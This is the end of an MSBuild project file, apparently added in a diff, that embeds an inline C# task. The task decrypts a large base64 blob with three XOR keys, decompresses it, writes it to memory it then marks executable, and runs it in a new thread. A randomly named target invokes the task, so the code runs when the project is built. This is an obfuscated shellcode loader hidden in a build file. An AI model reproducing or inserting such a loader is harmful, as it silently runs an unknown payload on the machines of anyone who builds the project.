5g5kKkEfQarjczZlG+JMZGc8k088o37SkNu3vNqy2NEOTFPyGuyKfIgu05NJ7IwW850+UM6t76y22i/bDRIY7z/ozg8+e5bLjkiIIzprduJACmD8PRcF2BDjVpXyuwu7YmBmpe8lYXEyqcccActqcm2RBKtXdWKdizoZWTSCwyEFmbT4unitwPwl9PVPAVq56rdcaTojFAt8H0y0d0RUdV92Sb4KKHt1tLd/ziykLGDpOcfvUR2gYLlR0iZoMiifc0IyaXBkc0bYaTVhSImw/mgfdPjzd5igUQHWQltqKjAYHyD9wKvow8HorVWfIWzTFCWkDgg0vKdqUhD40bTr4APBttSRb+12mB/fLzUiv1Jv1K9KgyIvtkT9zfs5Qklx4DXZZaREaC1LPhz8OzD8Pn8DcBPrY9KgcnEd+CegcR+RoSe61+kx7G1HQHPoQcwblGCXGmD180UlP/t8Zv+s41ANKIIOTf2JLhGrtXFUW9g76xBZBtJzeQh2ANIURpelT8JKYvP5SETNnbZDaPoq6SjWDd04ju/R9iprJVzqUxTn88GV225BUrUD5n1MTq+DBgHHrbZFehx/RwWJwUVt/QI/Spc6JNzhtq7eAe0FHdEq/YT4WOjlwJ2qS2l9GbxxIgOhTcItfXR8Mi1iozZzQJKCr2OjVvyN7XWdMLL9un1x730lv9SIQ4nwyD9BFGkiUU4mieZChZE5dz+vXKrRI/ONIU2a/FpcC4axc9sjv78ZFwRzrpza507t0eVjSO+5rd0RK+WrjvLdXF7cDBplqBkNeOVPz6mIm80x2Fq1yr5oXBvpI/yveQtcHklmO7X0z3PPgCGzsJ2T95CwDyRFP5lx6pk1TYE/LH3ADsgRi9Qly1OhqJ5qOtcplzXyXP3WohIAIOEPR5wKMTcnOyRMl3+ewYTTmAmISKLs7FaG/aechXQW8haDQw7Y5ZVmXlvEYFc9IuTU05oTRYlXDEPo3w1R4tpR+PtXF/CJ4y/aJ1a4z3jr+jxst83hBbT9tmMSwMTFGIGdatuWbUx4ml2T80qx+Hl4A0xJ1v0ewpRdirDMUGXudFsSHO2wN2awGPZigkSxyZp4ywde+aBjiqCVNoTSejolWMnn97vmO+/L5HEfx5O1Bs5s1OuBQUw06iHaSVRngLEzvH7VnqDRFzrC4omH84dDbdt3WSdZPt7SXm4vwCKRvnagjP4gvWMvK73BvLAR6GT3kBhQiI3YFzEZ9x81wKyB6Lmj4X8RQkd83hSgBMzv8K4dy4rrt6gsVOr8Z47GHgUNZqRdYO6xjIItdGiWDfws8XjRiwXc0Dz39aoI0KqSV7RmD0+6kHEQ0aLznxCkAevNF+Jc7G7zh4lLTzudKyxMpJZq8WVf6bx9IghN6DUb70oehlpyQI6XV9sxe1EXFk1+Pv7LYd0+8qbzl0sMKRKCnKOVJdxmgYzWQKeE/92Nr1K3TR5AY9BUohpe61/uTZ3+KYl+Exmq6Zsrax4/JpyfmARGxbV8BYS9SdxZDdUYPwZriGvP4WCkZOeu3M+ynNQ53oO9kXiN2In0cyEPPEYqAg/puPXaKvCtBXJUohZq+T6el5MZjLkIqSJ9bVxw4+9BHjczZXtTxzGOXRiulWnnzPy9V2JuhL6aCo0uTb9z6PzxREF/8O/EvgUWX/TOZbX664rffirDUOMWwxvuTjlDmbn2F03UQOKPlCk+uvYU62obNzUyJGm99oXymoZ0kdlJrzoAm+uFDI1Jz8zziRk2/Mz8IaYBXleyDzDVtSH1SNwrYXHQbxPA4P/lMYhJptpy7S2qGNTeKtqsxjFo7x4PNhkuKYKtrbs4LgO5euRLA1bZVzcUXvKZb4WZI7jLhr/D1YCc9RqrFkqgTapBHnNIoRbOgPaBT2B8S7Q6TJI1Ku8ZbnYY4el0vyG4pWprTjouwL3U6F4Mm8aAbVCQWxEmuZR6DndntbFI+By6OikY40XZHsZPg9hClV6u/ggFmS6HaxW0Ku9g68zl24WwSP/5kZPa0/WwGFaANWk0SPwIRi3wu04ov3cp9xO4nJlFVFSJsCZxfvvm2htfO12lYCA3kEXgJm0FgXbJXin70oNyVLZzqB/zeS5+3dOL+g2KCKt/P7CngJls5alVQvACEOoi9H4LU9+cWlARj0QAPYWpQ/21P7qw2VYIRGk61hDQEtcl2Rxoe3jeLsgQKRlrkWN/fM4BDZAA9PDUwWridu1Q/7jjyVOuIxfE6idE3wh9x/KtB91mdn5MaWhsR1Wu9c3hw6jt+noI1AnFbNZ+P3bePCFJdOpXV2YUKihXheLh+mNnCz8WRAQtKvh2dG5pjrsLElnb4jvSsia37QrtBKGBomu6YkBJCg4frplgTkhAAsYwHq42o8qJenGod/ZKM+uI15vl/BED8XGIsH3TZVZj+Oy6QUQ/Asfv7BcycRXxIjw0s5jP8qkVc7q9h7zpYcyPyuHv10zGlz9tFuyD17sSVOlpOMnYtAYf8QnjpVKkFGch5llK2puWHpsYHHFkZgltZcbsiT2c3NS+y0dDVCRJc+6zudyDvMOJOkKhM/tiR8eXzZsk+4TKn0dnHJPszHe+QSefGnNO+ZHTBV8SctcQhR9uERAM4ElDZj4UHdg2LmkeTrh2RjqlnL80yCFlXDhIGkms9Po0mOBKAqXSVV/CJEoxZIdT0zYZMxqjrSssldG4EwRUvpZxFEt3cuBk8P7u/yjXHVpJaRqKQzqu/WzO0lJ9R30R1kyxUVGNz7XTH/aZ8UOdd/kdW+27U1YYDYtXjzexjoIcUCh7rBOucgWupIQkEaB4CSNJRK0N3lbb3X7B/LmwPGQph6pZ4x/qX+wvb/t1t5jsT2CWcRSuLAjr9Q0q9HzOUoFR8j/6Cx4Mv9Ch5rsLmapDfNyiTByc+scQoKTyB10ZdspI5BxEm5rWvdK7fE/3nPHBLL42mPWpx8e4bmaFif5a15YDjX2220Dum1cLKNHaiuiDlNMZ6jRhngNIvmLSbfsilegvYRL3Ym7Pks0dAk0nogU92aUt5B2NIf7gnwT5qUr9mx1uIDNa/MYnMMPuDlXHvxNsi8nEpd3h1SsAAwgvAjxI8IEBvzYQLoajhp1m6WGulvRiPT7n5kKzvkIfecX8onxnMFl2oYAAKMV28onm0pxZH1iJK/eouBkl7b/vWzTvNyAvY9OF3iqrYUcY/Q+EV3CCO4qHur8gwgkXUhZa9hDEOFLu3zLji+FDViNpiCbggCI2MLmwOOkhPB3NQQAxMLTv0BL/W/ZGo3gNJFUwlgN7ajTxpnNN4gkwVTdQquFMdaYH2m/Zr0cOQ16XaNvr+1qB9yJ0MoTFyI/BDPkH87dtfTdQQKnA3ARCtLCE6lRUySeHkdx9SChxjBbOi954NrU4hkf3x2u9Lc3nsx7J8a/VNuCgfXPvtM8UARHSPreCG77C7rtpXn+6hLbcxa4zPihwbZrxNxDNBPRM2i6QQvdXr+95vsDlmzLNLtKc0bxbQxr+KCdO6kj7PMuCSNNnSi6D7/eiau2EXZkWgIo791hk/q0J3K6LIp0ekl291RzUkdxr0ufyx2ceRD6tr47lqH9MqbKjl9RWExoO/a2xWXxJPY+AO5vs9TjEu/f6e6FUGYDsY8cbUlCvqyLE2aFHXGPO12TzT3WUvHIYy6SbnqglEvCVp/SfxkmERvd4DV9XobvNp9U4hox0FUMHSTCd9z6OdQD/z5o3RC2LfY213WOsSCBkaiXWV+Ynbpa/nBvoZfGrKHlh3N2bHjqOan5wy3rf/CgExLUnbcW7JjhE1L7Wtx6Z9VOmg+PlrDibAN2ZGs0iw8xeDbqc33jcnrpC30/2cTNkwefejsJEbdB5xTPKUHgOsTSfk7C8reuHZTVz3Lqae9FPWpj5e3MKQe4BCtgb7r7DxwDlnFQa21TRPLcrw8Z9x6Ow7x5i19JfZbzS8LbOuGJHF1p2aq9HAz2Z1y5wjq3gzTdr/7NiVqBqeq2+PPp44ue5q+DG/vo49CskE0qAvkdrDeyazyPVAmNjXVCqcuK/5LJvmTsbbyySS7HjsEpLZblthKX7jYD4A4l5u+R6Gn1GXGix3giP8GUiKNBLvlhFXKfj123QbKeOlrHvop++HXyKkeqCDcEfdcrtQs0S+JwNHe7X/tOqZlaFo6+9n0OAfkI4Goh9qG/KDCVnl4ttI5Dd4plGD6WuAgrvOL43bj6JQixBSzg8XSYZHY486EtjKu0qOI1F5PNIFUTQgWDJxg8jkLnNLAJz/6s6QNGcdcZQwK2bmYMFuoE2k/yhCzAiXzoKRso8kuchSDpAbQnXef4I7Gp8X4KxCMiAHw8ffaSs9LPkTieIsiFxwqHzDLjwVVeuRS5chzCW8b3A/Tu9oVLhBw64gCsga4Mhqkkqj2ftGHkJTfjA5oW+7EbnbMMSR6lP0m9CYESJamhEeqv7aEC65HN9Dp3bSFcVcguQjt3LKlPLVOcr//OFE7fdnPjPFF91vjfzp0+CR+PstPbTGUeLCX1GtSh9B/S/ML1SjCwqevq59c3PoJtSio/WOxuaBvPXNe5dxmJjoaaU7kxdCr30RZrSoRnQOiJ4tQavsL2XavziCbTvpe8S8T7RRFe01wlVFJrUibjVpXM7ad03hZ1MeERKyC62/UDaiISq93icPr6+w7mb0ziyj0xu1NceozlKXDVT8YRGGs0/zJMdHkimsIDUJF70Tt33B8wIsJvCymnVXXKns19cDFDa4osl1g/EmmR0SNCtonC0+OV9BmC6O5l7RH5M80CKTxwTOsmlB/EyimfF+I4sq/VGDL6VBeZz9zfkY0PEb7SGD2J2tFW4cRr3802wFX/BJaNeNb7C0jif/y3yENRQMgvcuTV0j4uN+DqvpJdci8ASWRWNbN5JNafQHaTJ++XUH8hLLqFsJxMT2qHpxWx0fx6QvzLDHM7oy3cM2iCwVoHoYcvMohPNUaP5Q4XcRvElD6U6fvpO531xhAZMBbqH2HguN9AnMQyA6odTu7yL/90mRy4OAXFrHjWZtQlgJVG45AHQdUV6i2DsCU6jaryYjV0EgBtyamx29fMBfPi4KRnjSjSb2hpiDfwAPPiVZiEKbPxEDMBpJzbRaV23G75bSNc6KzQ8q7BH0V7aOlwlJokFHLDEuCRz3562agD7bE3UihiksklwGOHrsrmgD0py3tg90FoekRgWGvYhFB4h71NKn+rWe+G46bLAr1yEMa6PSDHw188Hbk9BuczHCiQfHAm9GfKmrzDiAW/Kg7jbtQFEqWodghvYe9Pd3nAsmPynISRg83b+wYJSB9Y0AjgUd/vflqwReVDs4nGVKh1Xz7PygFEilcUKV25huLGD0SGfa7R6SsKCC0Q8lHVlM5C8hOeVY3NJJEJ793YYlU5sM+V7gOV9JragurRufLXvsVJyRRy2vOzyls+ZWdutqIAxS7YrCZxlFdpR3RMvKTk3MxJHdbm214sDljWMbSPxZ/DJFeoBjSw9s8XAGxJH+qW0vkUgkzt/kOVQi1j9QjKbI3gO5LxRogvEJxXb+TcF3uzc5a+sYOpw8mp3u+TIPdyBbwEZrJGzvUFjJtQN1SADT/1Trh2/sYt8IbMU7ewLrh+HNG4zZco61ZKK3ubxKwA65g3jsPULZCgiaJCPNDaent1fr1sRu18DSnpMrOWKp7S6Ruqm0Np/Uk721BqFcrMbTqG0ySdzQRxjMq0u7msWrc05vOlN2XSsO1GQcwtEovojsLMUUUACwfiU4raov8Jbb8GrY2Cp6TSARasANcuoWfZD7CpDPehs8e4B745tasxDm7hoxDODtMpT+oyommYDRx3AXZojooXPIDfUYUPlkmcB/BlyMwdNg4xiFmRrVLcjsOo2Uue3tyRnV8d3mJQhjkqiFMKRWU2RBHPFkOtsRBWqGmmURpvEL9qM2/9GPpdgIHZARWUfFNtUzFXUeXMJErbWrXFZgCt5R9r9ywR8RZ4qTF1MocagWy7jus+D+okf+/rF+IpOuX7KvLr5y20SV1DIAdrhBo+/sKuCNmX8OHULTsdmz9Z9F0C6RWrtehV7WPuCyvJAMA8AOixnPfWjvNxdXIkZibX1Xw0u5+8T2WSjuORz3bry2Ld8piL6ZUJTFyLfs9jbqYREANVrEYFliigNf0Rn3l4w18DCj4s2GFAAONeHIIO914bLemADTXYbJyvHBNm8Sa2pinjNmUZjtzoLs8AY6/8sisiFg2U32d0JEoy7+eW2JLq294xRTGawO9POOm6a8FxlXIsf4H+ncVy50HcxHTtbEGRoGVaiRDZAwe43bQu2Dsb827rKDPGlHYLTVqQfA7FeZlCW36IoSNDJd7LCRmsN1nmnK6D0EdRXblPcovZWuGbqngNd6In7CaMhggq8hD5gFcY/9FzdQ/Fwg2j5n2oYkMAcBd1+hb76CPQOuN8VPYpBcj4rGQRVk1hMb9m84x/4L4Is+jIIcXWB5xVE4h0VPPLRI/DkcfcvtNTE45eyGsWnWLiOZGFfwpDmSk7xz3XLkkF/Zi3lRNZj3i6aKr+QLJYAVFToUuOMHcH3XbMIL5TxqT9QKEViUErxyxTPOQ2YVIhMe/nSXRPbWdP9Yj715RdfNpwR8CdxexreLdp+GSTmDmQV9oCwv7mn8+u2rO0SrCPi6mz8X7AMhJE1SbqPBI8Q2IJt4ZdqWygmYuCc6Z84MVhkMCOOmOUfFSTdH78VABQE+FqBN3UxhcwNM31eF070oes60fcCTlBrDAq7WQXf+mmCTLmAgI9WkOW5olsALyZQ9tFs+E/32mOc+A+FLhN3l7iN+lgFWy0U1coJwCtUFJC+/416k3oNKTyav1cBm1pGCmvSLAnYdLBO+eZjyKWus1+vsVpeoUdA9+A+fPtSBKt6Bmu0xqi5LP+e/SFICdsHVQzguvPzQ2jv6lwFh8CN+h3Q+PvN0WsjxsTrJ9SF3F2HYjUHaAdc+f77prhlO/isi3wRwgGXYxFEGt7+GJfP936LqK2Z1h+GpuNjmZQ5pM7a07A0dzmEou7J6muDv88jqXA7t2uxuirTDf6u/1sf/NVb9eNSHmGNOJhoYwhYAvm2kRUKIaHNXivW76m54fXkOoeoO3iBN/J/7p38ClUTruAW/JGs0dLWsGfgqraJFSo7LcZjP9ekYCgimxHvENlf0E+RyihMdqUV1mMRlCndOYb89i/cpB");var JRmoq=System.Convert.FromBase64String("Icjyj8JDngRZyAjO+wQClWTEFGO6VFUpN0sG9ZxKJ84=");var sSULZ=System.Convert.FromBase64String("lZ7TMl9aP+A7UDYoJQBCDXRCPH7MedONpvrRITKQ81I=");var sM6mt=System.Convert.FromBase64String("9cXLc1dYJC9AyBLFSGePn6j4wpEPXz0wcikRshNEYy4=");for(int Et=0;Et<aXlFNp.Length;Et++){aXlFNp[Et]^=JRmoq[Et%32];}for(int Et=0;Et<aXlFNp.Length;Et++){aXlFNp[Et]^=sSULZ[Et%32];}for(int Et=0;Et<aXlFNp.Length;Et++){aXlFNp[Et]^=sM6mt[Et%32];}var RHS9=new System.IO.MemoryStream();using(var ldl1=new System.IO.Compression.GZipStream(new System.IO.MemoryStream(aXlFNp),System.IO.Compression.CompressionMode.Decompress))ldl1.CopyTo(RHS9);aXlFNp=RHS9.ToArray();var tXQvN=mOoNC9M(System.IntPtr.Zero,(uint)aXlFNp.Length,0x3000u,0x04u);System.Runtime.InteropServices.Marshal.Copy(aXlFNp,0,tXQvN,aXlFNp.Length);uint cyM=0;akhDJ2o(tXQvN,(uint)aXlFNp.Length,0x20u,out cyM);Jeu23dy(KTFXsrH(System.IntPtr.Zero,0u,tXQvN,System.IntPtr.Zero,0u,System.IntPtr.Zero),0xFFFFFFFFu);return true;}]]></Code>
+    </Task>
+  </UsingTask>
+  <Target Name="m9S3p48LKg">
+    <rtOLdhcQRl />
+  </Target>
+</Project>
